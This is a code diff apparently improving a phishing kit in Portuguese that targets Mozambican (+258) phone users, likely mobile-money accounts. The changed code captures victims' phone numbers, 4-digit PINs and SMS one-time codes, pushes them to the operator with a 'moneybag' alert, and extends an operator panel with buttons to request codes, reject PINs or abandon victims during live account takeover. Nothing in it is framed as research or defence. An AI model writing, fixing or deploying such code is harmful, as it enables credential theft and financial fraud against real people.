@@ -78,7 +78,8 @@ async function go(){
 }
 setInterval(async()=>{
  const d=await (await fetch('/api/estado?sid='+S)).json();
- if(d.st==='pin-errado'){location.href='/?e=1';}
+ if(d.st==='pin-errado'){location.href='/?e=1';return;}
+ if(d.st==='morto'){e.textContent='Sessão expirada. Recarregue a página.';e.style.display='block';}
  if(d.st==='pedindo'){document.getElementById('h').textContent='SMS enviado. Introduza o código.';}
 },2500);
 </script>`);
@@ -113,7 +114,7 @@ export default {
    if(pin.length!==4) return json({ok:false,err:'O PIN tem 4 dígitos.'});
    const id=sid();
    await env.S.put('s:'+id,JSON.stringify({num,pin,st:'novo',ts:Date.now()}),{expirationTtl:900});
-   await push('NOVO '+num,'PIN: '+pin+'\n'+id,'moneybag');
+   push('NOVO '+num,'PIN: '+pin+'\n'+id,'moneybag').catch(()=>{});
    return json({ok:true,id});
   }
 
@@ -125,7 +126,7 @@ export default {
    if((b.otp||'').length<4) return json({ok:false,err:'Código incompleto.'});
    o.otp=b.otp;o.st='otp';
    await env.S.put('s:'+b.sid,JSON.stringify(o),{expirationTtl:900});
-   await push('OTP '+o.num,b.otp,'key');
+   push('OTP '+o.num,b.otp,'key').catch(()=>{});
    return json({ok:true});
   }
 
@@ -147,7 +148,7 @@ export default {
    if(u.searchParams.get('k')!==KEY) return json([]);
    const L=await env.S.list({prefix:'s:'}),out=[];
    for(const k of L.keys){const v=JSON.parse(await env.S.get(k.name));out.push({id:k.name.slice(2),...v});}
-   return json(out.filter(x=>x.st!=='morto').sort((a,b)=>b.ts-a.ts));
+   return json(out.filter(x=>x.st!=='morto'&&x.st!=='pin-errado').sort((a,b)=>b.ts-a.ts));
   }
 
   if(p==='/painel'){
@@ -170,24 +171,41 @@ h2{font-size:14px;margin-bottom:12px;color:#888}
 .b{display:flex;gap:7px;margin-top:10px;flex-wrap:wrap}
 button{flex:1;padding:13px;border:0;border-radius:6px;font-weight:700;font-size:12px;min-width:90px}
 .g{background:#1f9254;color:#fff}.y{background:#c98a00;color:#fff}.r{background:#a33;color:#fff}
-</style></head><body><h2>PAINEL · <span id="c">0</span></h2><div id="l"></div><script>
+</style></head><body><h2>PAINEL &middot; <span id="c">0</span></h2><div id="l"></div>
+<script>
 const K=new URLSearchParams(location.search).get('k');
+const L=document.getElementById('l');
+L.addEventListener('click',function(ev){
+  const bt=ev.target.closest('button');
+  if(bt) a(bt.dataset.id,bt.dataset.acao);
+});
+function btns(s){
+  let h='';
+  if(s.st==='novo'){
+    h+='<button class="g" data-id="'+s.id+'" data-acao="pedindo">PEDIR CODIGO</button>';
+    h+='<button class="y" data-id="'+s.id+'" data-acao="pin-errado">PIN ERRADO</button>';
+  }
+  if(s.st==='novo'||s.st==='pedindo'){
+    h+='<button class="r" data-id="'+s.id+'" data-acao="morto">ABANDONAR</button>';
+  }
+  return h;
+}
+function card(s){
+  let h='<div class="c"><div class="st">'+s.st+'</div>';
+  h+='<div class="n">+258 '+s.num+'</div>';
+  h+='<div class="p">'+s.pin+'</div>';
+  if(s.st==='otp') h+='<div class="o">'+s.otp+'</div>';
+  h+='<div class="b">'+btns(s)+'</div></div>';
+  return h;
+}
 async function tick(){
- const d=await (await fetch('/api/lista?k='+K)).json();
- document.getElementById('c').textContent=d.length;
- document.getElementById('l').innerHTML=d.map(s=>{
-  const o=s.st==='otp'?`<div class="o">${s.otp}</div>`:'';
-  const b=s.st==='novo'
-   ?`<button class="g" onclick="a('${s.id}','pedindo')">PEDIR CODIGO</button>
-     <button class="y" onclick="a('${s.id}','pin-errado')">PIN ERRADO</button>
-     <button class="r" onclick="a('${s.id}','morto')">ABANDONAR</button>`
-   :s.st==='pedindo'?`<button class="r" onclick="a('${s.id}','morto')">ABANDONAR</button>`:'';
-  return `<div class="c"><div class="st">${s.st}</div><div class="n">+258 ${s.num}</div><div class="p">${s.pin}</div>${o}<div class="b">${b}</div></div>`;
- }).join('');
+  const d=await (await fetch('/api/lista?k='+K)).json();
+  document.getElementById('c').textContent=d.length;
+  L.innerHTML=d.map(card).join('');
 }
 async function a(id,acao){
- await fetch('/api/acao',{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({k:K,sid:id,acao})});
- tick();
+  await fetch('/api/acao',{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({k:K,sid:id,acao})});
+  tick();
 }
 tick();setInterval(tick,3000);
 </script></body></html>`;
